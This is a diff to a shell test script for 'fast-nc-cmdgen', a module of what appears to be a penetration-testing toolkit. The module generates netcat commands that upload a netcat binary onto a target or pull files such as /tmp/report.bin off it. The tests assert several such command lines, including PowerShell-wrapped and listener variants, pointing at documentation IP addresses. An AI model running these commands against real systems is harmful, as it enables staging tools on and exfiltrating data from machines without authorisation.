@@ -116,14 +116,11 @@ set -e
 grep -Fx 'ii: fast-nc-cmdgen: lhost is not set; use ii s lhost <ip>' "${tmp_dir}/t7.err"
 export lhost=192.0.2.10
 
-# 8. Missing nc_path fails with a hint (status 1).
-set +e
+# 8. Missing nc_path now defaults by shell (cmd -> nc.exe) and upload proceeds.
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell cmd \
   --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t8.out" 2>"${tmp_dir}/t8.err"
-t8_status=$?
-set -e
-[[ "$t8_status" == 1 ]]
-grep -Fx 'ii: fast-nc-cmdgen: nc_path is required (target nc location); use --nc-path PATH' "${tmp_dir}/t8.err"
+[[ ! -s "${tmp_dir}/t8.err" ]]
+grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe' "${tmp_dir}/t8.out"
 
 # Download tests run from the tmp dir so the default ii-loot landing stays local.
 cd "${tmp_dir}"
@@ -193,8 +190,8 @@ grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc32.exe' "${tmp_dir}/t9.out"
 
 # 16. No subcommand prints module usage (both directions); unknown options fail with status 2.
 ii m fast-nc-cmdgen >"${tmp_dir}/t10.out"
-grep -Fx 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) --nc-path PATH [--lfile P] [--rdir D] [--lport N]' "${tmp_dir}/t10.out"
-grep -Fx '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) --nc-path PATH [--rfile P] [--ldir D] [--lport N]' "${tmp_dir}/t10.out"
+grep -Fx 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]' "${tmp_dir}/t10.out"
+grep -Fx '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]' "${tmp_dir}/t10.out"
 set +e
 ii m fast-nc-cmdgen upload --shell cmd --bogus >"${tmp_dir}/t11.out" 2>"${tmp_dir}/t11.err"
 t11_status=$?
@@ -217,5 +214,45 @@ ii m fast-nc-cmdgen >"${tmp_dir}/c2.out"
 II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell bash \
   --nc-path nc --rfile /tmp/report.bin >"${tmp_dir}/d7.out"
 grep -Fx 'nc -q 0 192.0.2.10 443 < /tmp/report.bin' "${tmp_dir}/d7.out"
+
+# 19. --pic single match copies directly (no TUI); clipboard gets the target cmd.
+II_FNC_FREE_PORTS='443' II_CLIP_CMD="cat > ${tmp_dir}/c19" \
+  ii m fast-nc-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic nc \
+  >"${tmp_dir}/p19.out" 2>"${tmp_dir}/p19.err"
+[[ ! -s "${tmp_dir}/p19.err" ]]
+grep -Fx 'copied nc to clipboard' "${tmp_dir}/p19.out"
+grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe' "${tmp_dir}/c19"
+
+# 20. --pic keyword with no match errors (status 2).
+set +e
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" --pic zzz >"${tmp_dir}/p20.out" 2>"${tmp_dir}/p20.err"
+p20_status=$?
+set -e
+[[ "$p20_status" == 2 ]]
+grep -Fx "ii: fast-nc-cmdgen: no transfer method matches 'zzz'" "${tmp_dir}/p20.err"
+
+# 21. --pic without keyword and >1 method opens the picker; selection is copied.
+II_FNC_FREE_PORTS='443' II_TEST_SELECT='power' II_CLIP_CMD="cat > ${tmp_dir}/c21" \
+  ii m fast-nc-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic \
+  >"${tmp_dir}/p21.out" 2>"${tmp_dir}/p21.err"
+[[ ! -s "${tmp_dir}/p21.err" ]]
+grep -Fx 'copied power to clipboard' "${tmp_dir}/p21.out"
+grep -Fx 'powershell.exe -NoProfile -Command "nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe"' "${tmp_dir}/c21"
+
+# 22. --connect (TLKC): target listens, Kali dials rhost with a retry loop.
+rhost=203.0.113.50 II_FNC_FREE_PORTS='443' \
+  ii m fast-nc-cmdgen upload --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --connect \
+  >"${tmp_dir}/p22.out" 2>"${tmp_dir}/p22.err"
+[[ ! -s "${tmp_dir}/p22.err" ]]
+grep -Fx 'nc.exe -l -p 443 > %TEMP%\nc64.exe' "${tmp_dir}/p22.out"
+grep -Fx 'connecting to 203.0.113.50:443 (waiting for target listener; Ctrl-C to abort)...' "${tmp_dir}/p22.out"
+grep -Fx -- '-q 0 203.0.113.50 443' "${tmp_dir}/nc.log"
+
+# 23. Missing nc_path defaults to 'nc' for bash.
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell bash \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/p23.out" 2>"${tmp_dir}/p23.err"
+[[ ! -s "${tmp_dir}/p23.err" ]]
+grep -Fx 'nc 192.0.2.10 443 > /tmp/nc64.exe' "${tmp_dir}/p23.out"
 
 print 'fast-nc-cmdgen contract passed'
